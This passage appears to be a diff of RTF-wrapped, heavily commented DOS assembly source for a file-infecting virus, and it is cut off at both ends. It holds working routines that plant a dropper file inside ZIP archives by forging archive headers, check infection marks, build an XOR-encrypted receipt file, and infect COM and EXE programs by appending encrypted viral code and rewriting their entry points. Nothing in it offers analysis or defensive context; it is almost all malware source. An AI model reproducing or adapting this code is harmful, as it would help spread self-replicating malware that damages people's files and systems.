+\par \tab      mov     ax,[bp-1ch]\tab  ; AX = low-order word of filesize
+\par \tab      mov     ds:[12h],ax\tab  ; Store low-order word of compress...
+\par \tab      mov     ds:[16h],ax\tab  ; Store low-order word of uncompre...
+\par \tab      mov     ax,[bp-1ah]\tab  ; AX = high-order word of filesize
+\par \tab      mov     ds:[14h],ax\tab  ; Store high-order word of compres...
+\par \tab      mov     ds:[18h],ax\tab  ; Store high-order word of uncompr...
+\par \tab      mov     ax,0ch\tab \tab  ; AX = filename length (12 bytes)
+\par \tab      mov     ds:[1ah],ax\tab  ; Store filename length (12 bytes)
+\par \tab      xor     ax,ax\tab \tab  ; AX = extra field length (0 bytes)
+\par \tab      mov     ds:[1ch],ax\tab  ; Store extra field length (0 bytes)
+\par 
+\par \tab      mov     cx,1eh\tab \tab  ; Write thirty bytes
+\par \tab      call    write_file
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      nop
+\par \tab      mov     cx,0ch\tab \tab  ; Write twelve bytes
+\par \tab      nop
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     bx,[bp-14h]\tab  ; BX = file handle of CALLFAST.COM
+\par \tab      call    set_pos_sof
+\par copy_callfas:
+\par \tab      mov     bx,[bp-14h]\tab  ; BX = file handle of CALLFAST.COM
+\par \tab      mov     cx,400h\tab \tab  ; Read one thousand and twenty-fou...
+\par \tab      call    read_file
+\par \tab      cmp     ax,00h\tab \tab  ; Read all of the file?
+\par \tab      je      copy_cds_\tab \tab  ; Equal? Jump to copy_cds_
+\par 
+\par \tab      mov     cx,ax\tab \tab  ; CX = number of bytes actually read
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    write_file
+\par 
+\par \tab      jmp     copy_callfas
+\par copy_cds_:
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    set_pos_sof
+\par cpy_cds_loop:
+\par \tab      mov     ax,[bp-0ch]\tab  ; AX = number of central directory...
+\par \tab      cmp     ax,00h\tab \tab  ; No central directory file header?
+\par \tab      je      wrt_last_cds\tab  ; Equal? Jump to write_last_cds
+\par 
+\par \tab      dec     ax \tab \tab  ; Decrease number of central direc...
+\par \tab      mov     [bp-0ch],ax\tab  ; Store number of central director...
+\par 
+\par \tab      mov     ax,'KP'             ; AX = low-order word of central d...
+\par \tab      mov     ds:[00h],ax\tab  ; Store low-order word of central ...
+\par \tab      mov     ax,201h\tab \tab  ; AX = high-order word of central ...
+\par \tab      mov     ds:[02h],ax\tab  ; Store high-order word of central...
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      mov     cx,2ah\tab \tab  ; Read forty-two bytes
+\par \tab      mov     dx,04h\tab \tab  ; DX = offset of central directory...
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     cx,ds:[1ch]\tab  ; CX = filename length
+\par \tab      mov     dx,ds:[1eh]\tab  ; DX = extra field length
+\par \tab      add     cx,dx\tab \tab  ; Add extra field length to filena...
+\par \tab      mov     dx,ds:[20h]\tab  ; DX = file comment length
+\par \tab      add     cx,dx\tab \tab  ; CX = number of bytes to read
+\par 
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      mov     dx,2eh\tab \tab  ; DX = offset of central directory...
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      add     cx,2eh\tab \tab  ; Add size of central directory fi...
+\par \tab      call    write_file
+\par 
+\par \tab      jmp     cpy_cds_loop
+\par wrt_last_cds:
+\par \tab      mov     ax,0ah\tab \tab  ; AX = version made by (version 1....
+\par \tab      mov     ds:[04h],ax\tab  ; Store version made by (version 1...
+\par \tab      mov     ds:[06h],ax\tab  ; Store version needed to extract (...
+\par \tab      xor     ax,ax\tab \tab  ; AX = general purpose bit flag and...
+\par \tab      mov     ds:[08h],ax\tab  ; Store general purpose bit flag
+\par \tab      mov     ds:[0ah],ax\tab  ; Store compression method (the fil...
+\par \tab      mov     ax,3021h\tab \tab  ; AX = last modified file time
+\par \tab      mov     ds:[0ch],ax\tab  ; Store last modified file time
+\par \tab      mov     ax,1ae1h\tab \tab  ; AX = last modified file date
+\par \tab      mov     ds:[0eh],ax\tab  ; Store last modified file date
+\par \tab      mov     ax,[bp-20h]\tab  ; AX = low-order word of CRC-32 ch...
+\par \tab      mov     ds:[10h],ax\tab  ; Store low-order word of CRC-32 c...
+\par \tab      mov     ax,[bp-1eh]\tab  ; AX = high-order word of CRC-32 c...
+\par \tab      mov     ds:[12h],ax\tab  ; Store high-order word of CRC-32 ...
+\par \tab      mov     ax,[bp-1ch]\tab  ; AX = low-order word of filesize
+\par \tab      mov     ds:[14h],ax\tab  ; Store low-order word of compress...
+\par \tab      mov     ds:[18h],ax\tab  ; Store low-order word of uncompre...
+\par \tab      mov     ax,[bp-1ah]\tab  ; AX = high-order word of filesize
+\par \tab      mov     ds:[16h],ax\tab  ; Store high-order word of compres...
+\par \tab      mov     ds:[1ah],ax\tab  ; Store high-order word of compres...
+\par \tab      mov     ax,0ch\tab \tab  ; AX = filename length (12 bytes)
+\par \tab      mov     ds:[1ch],ax\tab  ; Store filename length (12 bytes)
+\par \tab      xor     ax,ax\tab \tab  ; AX = extra field length, file co...
+\par \tab      mov     ds:[1eh],ax\tab  ; Store extra field length (0 bytes)
+\par \tab      mov     ds:[20h],ax\tab  ; Store file comment length (0 bytes)
+\par \tab      mov     ds:[22h],ax\tab  ; Store disk number start (0 bytes)
+\par \tab      mov     ds:[24h],ax\tab  ; Store internal file attributes
+\par \tab      mov     ds:[26h],ax\tab  ; Store low-order word of external...
+\par \tab      mov     ds:[28h],ax\tab  ; Store high-order word of externa...
+\par \tab      mov     ax,[bp-18h]\tab  ; AX = low-order word of offset of...
+\par \tab      mov     ds:[2ah],ax\tab  ; Store low-order word of relative...
+\par \tab      mov     ax,[bp-16h]\tab  ; AX = high-order word of offset o...
+\par \tab      mov     ds:[2ch],ax\tab  ; Store high-order word of relativ...
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      mov     cx,2eh\tab \tab  ; Write forty-six bytes
+\par \tab      call    write_file
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      nop
+\par \tab      mov     cx,0ch\tab \tab  ; Write twelve bytes
+\par \tab      nop
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     ax,'KP'             ; AX = low-order word of end of ce...
+\par \tab      mov     ds:[00h],ax\tab  ; Store low-order word of end of c...
+\par \tab      mov     ax,605h\tab \tab  ; AX = high-order word of end of c...
+\par \tab      mov     ds:[02h],ax\tab  ; Store high-order word of end of ...
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      mov     cx,12h\tab \tab  ; Read eightteen bytes
+\par \tab      mov     dx,04h\tab \tab  ; DX = offset of end of central di...
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     cx,ds:[14h]\tab  ; CX = zipfile comment length
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      mov     dx,16h\tab \tab  ; DX = offset of zipfile comment
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     ax,ds:[08h]\tab  ; AX = total number of entries in ...
+\par \tab      inc     ax \tab \tab  ; Increase total number of entries...\
+\
+\tab      mov     ds:[08h],ax\tab  ; Store total number of entries in...
+\par \tab      mov     ax,ds:[0ah]\tab  ; AX = total number of entries in ...
+\par \tab      inc     ax \tab \tab  ; Increase total number of entries...
+\par \tab      mov     ds:[0ah],ax\tab  ; Store total number of entries in...
+\par \tab      mov     ax,ds:[0ch]\tab  ; AX = low-order word of size of t...
+\par \tab      mov     dx,ds:[0eh]\tab  ; DX = high-order word of size of ...
+\par \tab      add     ax,3ah\tab \tab  ; Add size of central directory fi...
+\par \tab      nop
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     ds:[0ch],ax\tab  ; Store low-order word of size of ...
+\par \tab      mov     ds:[0eh],dx\tab  ; Store high-order word of size of...
+\par \tab      mov     ax,ds:[10h]\tab  ; AX = low-order word of offset of...
+\par \tab      mov     dx,ds:[12h]\tab  ; DX = high-order word of offset o...
+\par \tab      add     ax,2ah\tab \tab  ; Add size of local file header to...
+\par \tab      nop
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     bx,[bp-1ah]\tab  ; BX = high-order word of filesize
+\par \tab      add     dx,bx\tab \tab  ; Add high-order word of filesize ...
+\par \tab      mov     bx,[bp-1ch]\tab  ; BX = low-order word of filesize
+\par \tab      add     ax,bx\tab \tab  ; Add low-order word of filesize t...
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     ds:[10h],ax\tab  ; Store low-order word of offset o...
+\par \tab      mov     ds:[12h],dx\tab  ; Store high-order word of offset ...
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      add     cx,16h\tab \tab  ; Add size of end of central direc...
+\par \tab      call    write_file
+\par 
+\par \tab      mov     bx,[bp-14h]\tab  ; BX = file handle of CALLFAST.COM
+\par \tab      call    close_file
+\par 
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      nop
+\par \tab      call    delete_file
+\par 
+\par \tab      jmp     call_mark_
+\par test_receipt:
+\par \tab      mov     ax,[bp-12h]\tab  ; AX = found RECEIPT.IVA
+\par \tab      or      ax,ax\tab \tab  ; Didn't found RECEIPT.IVA
+\par \tab      jz      exam_extra \tab  ; Zero? Jump to exam_extra
+\par 
+\par \tab      jmp     call_mark_
+\par exam_extra:
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      mov     cx,[bp-22h]\tab  ; CX = high-order word of extra field
+\par \tab      mov     dx,[bp-24h]\tab  ; DX = low-order word of extra field
+\par \tab      call    set_pos_sof_
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par \tab      mov     es,ax\tab \tab  ; ES = segment of data buffer
+\par 
+\par \tab      mov     cx,400h\tab \tab  ; Read one thousand and twenty-fou...
+\par \tab      call    read_file
+\par 
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      lodsw\tab \tab \tab  ; AX = word of extra field
+\par \tab      cmp     ax,1492h\tab \tab  ; Found infection mark?
+\par \tab      je      comp_extra \tab  ; Equal? Jump to comp_extra
+\par 
+\par \tab      jmp     call_mark_
+\par comp_extra:
+\par \tab      lodsw\tab \tab \tab  ; AX = word of extra field
+\par \tab      cmp     ax,1776h\tab \tab  ; Found infection mark?
+\par \tab      je      load_extra \tab  ; Equal? Jump to load_extra
+\par 
+\par \tab      jmp     call_mark_
+\par load_extra:
+\par \tab      lodsw\tab \tab \tab  ; AX = 16-bit decryption key
+\par \tab      mov     dx,ax\tab \tab  ; DX =   "        "       "
+\par \tab      lodsb\tab \tab \tab  ; AL = number of file specifications
+\par 
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      mov     cl,al\tab \tab  ; CL = number of filespecification
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par decrypt_next:
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      mov     cx,07h\tab \tab  ; Decryption fourteen bytes
+\par decrypt_spec:
+\par \tab      lodsw\tab \tab \tab  ; AX = word of encrypted file spec...
+\par \tab      xor     ax,dx\tab \tab  ; Decrypt word of file specification
+\par \tab      stosw\tab \tab \tab  ; Store word of file specification
+\par 
+\par \tab      loop    decrypt_spec
+\par 
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par 
+\par \tab      loop    decrypt_next
+\par 
+\par \tab      mov     ax,ds\tab \tab  ; AX = segment of data buffer
+\par \tab      add     ax,40h\tab \tab  ; AX = segment of pathname
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "     "
+\par 
+\par \tab      push    ds \tab \tab  ; Save DS at stack
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      mov     ah,47h\tab \tab  ; Get current directory
+\par \tab      xor     dl,dl\tab \tab  ; Default drive
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      int     21h
+\par \tab      pop     ds \tab \tab  ; Load DS from stack
+\par 
+\par \tab      mov     ax,es\tab \tab  ; AX = segment of pathname
+\par \tab      add     ax,04h\tab \tab  ; AX = segment of end of pathname
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "   "  "     "
+\par 
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      mov     al,'\\'              ; AL = backslash
+\par \tab      stosb\tab \tab \tab  ; Store backslash
+\par \tab      xor     al,al\tab \tab  ; AL = zero
+\par \tab      stosb\tab \tab \tab  ; Store zero
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      mov     ah,2fh\tab \tab  ; Get disk transfer area address
+\par \tab      int     21h
+\par \tab      mov     [bp-26h],es\tab  ; Store segment of disk transfer a...
+\par \tab      mov     [bp-28h],bx\tab  ; Store offset of disk transfer ar...
+\par \tab      pop     es \tab \tab  ; Load ES from stack
+\par 
+\par \tab      push    ds \tab \tab  ; Save DS at stack
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+48h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of disk transfer area
+\par 
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      mov     ah,1ah\tab \tab  ; Set disk transfer area address
+\par \tab      int     21h
+\par 
+\par \tab      lea     dx,receipt_iva\tab  ; DX = offset of receipt_iva
+\par \tab      nop
+\par \tab      call    create_file
+\par \tab      mov     bx,ax\tab \tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      mov     [bp-14h],ax\tab  ; Store file handle of RECEIPT.IVA
+\par \tab      pop     ds \tab \tab  ; Load DS from stack
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      mov     dx,01h\tab \tab  ; Don't store backslash
+\par \tab      call    create_recei
+\par 
+\par \tab      mov     bx,[bp-14h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      call    set_pos_sof
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+48h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of disk transfer area
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "   "      "      "
+\par encrypt_rece:
+\par \tab      mov     cx,400h\tab \tab  ; Read one thousand and twenty-fou...
+\par \tab      call    read_file
+\par \tab      cmp     ax,00h\tab \tab  ; Read all of the file?
+\par \tab      je      set_dta_addr\tab  ; Equal? Jump to set_dta_addr
+\par 
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      sub     dx,ax\tab \tab  ; DX = -number of bytes actually read
+\par \tab      mov     cx,-01h
+\par \tab      call    set_pos_cfp
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      mov     cx,ax\tab \tab  ; CX = number of bytes actually read
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par encrypt_ipt_:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of RECEIPT.IVA
+\par \tab      xor     al,0ffh\tab \tab  ; Encrypt byte of RECEIPT.IVA
+\par \tab      stosb\tab \tab \tab  ; Store encrypted byte of RECEIPT.IVA
+\par \tab      loop    encrypt_ipt_
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      mov     cx,ax\tab \tab  ; CX = number of bytes actually read
+\par \tab      call    write_file
+\par 
+\par \tab      jmp     encrypt_rece
+\par set_dta_addr:
+\par \tab      call    close_file
+\par 
+\par \tab      mov     ds,[bp-26h]\tab  ; DS = segment of disk transfer area
+\par \tab      mov     dx,[bp-28h]\tab  ; DX = offset of disk transfer area
+\par \tab      mov     ah,1ah\tab \tab  ; Set disk transfer area address
+\par \tab      int     21h
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+40h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      mov     ah,3bh\tab \tab  ; Set current directory
+\par \tab      int     21h
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     es \tab \tab  ; Load ES from stack (CS)
+\par 
+\par \tab      lea     si,receipt_iva\tab  ; SI = offset of receipt_iva
+\par \tab      nop
+\par \tab      lea     di,filename\tab  ; DI = offset of filename
+\par \tab      nop
+\par \tab      mov     cx,0dh\tab \tab  ; Move thirteen bytes
+\par \tab      rep     movsb\tab \tab  ; Move RECEIPT.IVA to filename
+\par 
+\par \tab      jmp     open_filenam
+\par call_mark_:
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    infect_mark
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    close_file
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    close_file
+\par 
+\par \tab      lea     dx,temp_file\tab  ; DX = offset of temp_file
+\par \tab      nop
+\par \tab      call    delete_file
+\par inf_zip_exit:
+\par \tab      call    int24_load
+\par 
+\par \tab      pop     es ds di si dx cx bx ax
+\par 
+\par \tab      mov     sp,bp\tab \tab  ; SP = stack pointer
+\par 
+\par \tab      pop     bp \tab \tab  ; Load BP from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par infect_com   proc    near\tab \tab  ; Infect COM file
+\par \tab      push    bp \tab \tab  ; Save BP at stack
+\par \tab      mov     bp,sp\tab \tab  ; BP = stack pointer
+\par \tab      sub     sp,04h\tab \tab  ; Correct stack pointer
+\par 
+\par \tab      mov     ah,00h\tab \tab  ; COM executable
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     cs:[com_or_exe],ah  ; Store COM executable
+\par 
+\par \tab      mov     ax,ds:[00h]\tab  ; AX = word of original code of CO...
+\par \tab      mov     word ptr cs:[origin_code],ax
+\par \tab      mov     al,ds:[02h]\tab  ; AL = byte of original code of CO...
+\par \tab      mov     cs:[origin_code+02h],al
+\par 
+\par \tab      call    encrypt_copy
+\par 
+\par \tab      call    set_pos_eof
+\par \tab      mov     [bp-04h],ax\tab  ; Store low-order word of filesize
+\par \tab      mov     [bp-02h],dx\tab  ; Store high-order word of filesize
+\par 
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      mov     ax,cs:[tst_filesize]
+\par \tab      cmp     ax,01h\tab \tab  ; Don't test filesize?
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      je      calc_buf_seg\tab  ; Equal? Jump to calc_buf_seg
+\par 
+\par \tab      cmp     dx,00h\tab \tab  ; Filesize too large?
+\par \tab      jne     inf_com_exit\tab  ; Not equal? Jump to inf_com_exit
+\par \tab      cmp     ax,1000h\tab \tab  ; Filesize too small?
+\par \tab      jb      inf_com_exit\tab  ; Below? Jump to inf_com_exit
+\par calc_buf_seg:
+\par \tab      add     ax,(code_end-code_begin)
+\par \tab      jb      inf_com_exit\tab  ; Filesize too large? Jump to inf_...
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     cx,10h\tab \tab  ; CX = number of bytes to add to f...
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = filesize
+\par \tab      and     ax,0000000000001111b
+\par \tab      sub     cx,ax\tab \tab  ; CX = number of bytes to add to f...
+\par 
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = filesize
+\par \tab      add     ax,cx\tab \tab  ; AX = offset of virus within file
+\par \tab      mov     [bp-04h],ax\tab  ; Store offset of virus within file
+\par 
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     cx,(code_end-code_begin)
+\par \tab      call    write_file
+\par 
+\par \tab      mov     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)
+\par \tab      mov     ds:[00h],al\tab  ; Store JMP imm16
+\par 
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = filesize
+\par \tab      sub     ax,03h\tab \tab  ; Subtract size of opcode JMP imm16
+\par \tab      mov     ds:[01h],ax\tab  ; Store 16-bit immediate
+\par 
+\par \tab      call    set_pos_sof
+\par 
+\par \tab      mov     cx,03h\tab \tab  ; Write three bytes
+\par \tab      call    write_file
+\par inf_com_exit:
+\par \tab      mov     sp,bp\tab \tab  ; SP = stack pointer
+\par 
+\par \tab      pop     bp \tab \tab  ; Load BP from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par infect_exe   proc    near\tab \tab  ; Infect EXE file
+\par \tab      push    bp \tab \tab  ; Save BP at stack
+\par \tab      mov     bp,sp\tab \tab  ; BP = stack pointer
+\par \tab      sub     sp,04h\tab \tab  ; Correct stack pointer
+\par 
+\par \tab      mov     ah,01h\tab \tab  ; EXE executable
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     cs:[com_or_exe],ah  ; Store EXE executable
+\par 
+\par \tab      call    set_pos_eof
+\par \tab      mov     [bp-04h],ax\tab  ; Store low-order word of filesize
+\par \tab      mov     [bp-02h],dx\tab  ; Store high-order word of filesize
+\par 
+\par \tab      and     ax,0000000000001111b
+\par \tab      mov     cx,10h\tab \tab  ; CX = number of bytes to add to f...
+\par \tab      sub     cx,ax\tab \tab  ; CX =   "    "    "   "   "  "   "
+\par 
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = low-order word of filesize
+\par \tab      mov     dx,[bp-02h]\tab  ; DX = high-order word of filesize
+\par \tab      add     ax,cx\tab \tab  ; Add number of bytes to add to fi...
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     [bp-04h],ax\tab  ; Store low-order word of pointer ...
+\par \tab      mov     [bp-02h],dx\tab  ; Store high-order word of pointer...
+\par 
+\par \tab      call    write_file_
+\par 
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = low-order word of pointer t...
+\par \tab      mov     dx,[bp-02h]\tab  ; DX = high-order word of pointer ...
+\par 
+\par \tab      mov     bx,ds:[08h]\tab  ; BX = header size in paragraphs
+\par \tab      mov     cl,0ch\tab \tab  ; Divide by four thousand and nine...
+\par \tab      shr     bx,cl\tab \tab  ; BX = header size in sixty-five t...
+\par \tab      sub     dx,bx\tab \tab  ; Subtract header size in sixty fi...
+\par 
+\par \tab      mov     bx,ds:[08h]\tab  ; BX = header size in paragraphs
+\par \tab      mov     cl,04h\tab \tab  ; Multiply by paragraphs
+\par \tab      shl     bx,cl\tab \tab  ; BX = header size
+\par \tab      sub     ax,bx\tab \tab  ; Subtract header size from filesize
+\par \tab      sbb     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     [bp-04h],ax\tab  ; Store low-order word of pointer ...
+\par \tab      mov     [bp-02h],dx\tab  ; Store high-order word of pointer...
+\par \tab      pop     bx \tab \tab  ; Load BX from stack
+\par 
+\par \tab      mov     ax,ds:[14h]\tab  ; AX = original instruction pointer
+\par \tab      mov     cs:[instruct_ptr],ax
+\par \tab      mov     ax,ds:[16h]\tab  ; AX = original code segment
+\par \tab      mov     cs:[code_seg],ax\tab  ; Store original code segment
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      mov     ds:[14h],ax\tab  ; Store initial IP
+\par \tab      mov     cs:[initial_ip],ax  ; Store   "     "
+\par 
+\par \tab      mov     ax,[bp-02h]\tab  ; AX = high-order word of pointer ...
+\par \tab      test    ax,1111111111110000b
+\par \tab      jz      calc_ins_ptr\tab  ; Zero? Jump to calc_ins_ptr
+\par 
+\par \tab      jmp     inf_exe_exit
+\par calc_ins_ptr:
+\par \tab      mov     cl,0ch
+\par \tab      shl     ax,cl\tab \tab  ; Multiply by sixty-five thousand ...
+\par 
+\par \tab      mov     dx,[bp-04h]\tab  ; DX = low-order word of pointer t...
+\par \tab      mov     cl,04h\tab \tab  ; Divide by paragraphs
+\par \tab      shr     dx,cl\tab \tab  ; DX = low-order word of pointer t...
+\par \tab      add     ax,dx\tab \tab  ; AX = initial CS relative to star...
+\par \tab      mov     ds:[16h],ax\tab  ; Store initial CS relative to sta...
+\par \tab      mov     cs:[initial_cs],ax  ;   "      "    "     "     "    "
+\par 
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      mov     ax,ds:[0eh]\tab  ; AX = initial SS relative to star...
+\par \tab      mov     cs:[stack_seg],ax\tab  ; Store initial SS relative to sta...
+\par \tab      mov     ax,ds:[10h]\tab  ; AX = initial SP
+\par \tab      mov     cs:[stack_ptr],ax\tab  ; Store initial SP
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par 
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      jae     store_stack\tab  ; Above or equal? Jump to store_stack
+\par 
+\par \tab      jmp     short inf_exe_exit
+\par 
+\par \tab      nop
+\par \tab      nop
+\par store_stack:
+\par \tab      mov     ds:[0eh],ax\tab  ; Store initial SS relative to sta...
+\par \tab      mov     ax,100h\tab \tab  ; AX = initial SP
+\par \tab      mov     ds:[10h],ax\tab  ; Store initial SP
+\par 
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = low-order word of pointer t...
+\par \tab      mov     dx,[bp-02h]\tab  ; DX = high-order word of pointer ...
+\par 
+\par \tab      mov     bx,ds:[08h]\tab  ; BX = header size in paragraphs
+\par \tab      mov     cl,0ch\tab \tab  ; Divide by four thousand and nine...
+\par \tab      shr     bx,cl\tab \tab  ; BX = header size in sixty-five t...
+\par \tab      add     dx,bx\tab \tab  ; Add header size in sixty-five th...
+\par 
+\par \tab      mov     bx,ds:[08h]\tab  ; BX = header size in paragraphs
+\par \tab      mov     cl,04h\tab \tab  ; Multiply by paragraphs
+\par \tab      shl     bx,cl\tab \tab  ; BX = header size
+\par \tab      add     ax,bx\tab \tab  ; Add header size to filesize
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     [bp-04h],ax\tab  ; Store low-order word of pointer ...
+\par \tab      mov     [bp-02h],dx\tab  ; Store high-order word of pointer...
+\par \tab      pop     bx \tab \tab  ; Load BX from stack
+\par 
+\par \tab      mov     ax,[bp-04h]\tab  ; AX = low-order word of pointer t...
+\par \tab      mov     dx,[bp-02h]\tab  ; DX = high-order word of pointer ...
+\par \tab      add     ax,(code_end-code_begin)
+\par \tab      adc     dx,00h\tab \tab  ; Convet to 32-bit
+\par 
+\par \tab      mov     cl,07h
+\par \tab      shl     dx,cl\tab \tab  ; Multiply by one hundred and twen...
+\par 
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      mov     cl,09h\tab \tab  ; Divide by pages
+\par \tab      shr     ax,cl\tab \tab  ; AX = low-order word of pointer t...
+\par \tab      add     dx,ax\tab \tab  ; DX = number of bytes on last 512...
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par 
+\par \tab      and     ax,0000000000011111b
+\par \tab      jz      store_pages\tab  ; Zero? Jump to store_pages
+\par 
+\par \tab      inc     dx \tab \tab  ; Increase number of bytes on last...
+\par 
+\par \tab      jmp     store_pages_
+\par 
+\par \tab      nop
+\par \tab      nop
+\par store_pages:
+\par \tab      mov     ax,200h\tab \tab  ; AX = total number of 512-bytes p...
+\par store_pages_:
+\par \tab      mov     ds:[02h],ax\tab  ; Store total number of 512-bytes ...
+\par \tab      mov     ds:[04h],dx\tab  ; Store number of bytes on last 51...
+\par 
+\par \tab      mov     ax,ds:[0ch]\tab  ; AX = maximum paragraphs to alloc...
+\par \tab      cmp     ax,10h\tab \tab  ; Maximum paragraphs to allocate ...?
+\par \tab      jae     store_maximu\tab  ; Above or equal? Jump to store_ma...
+\par 
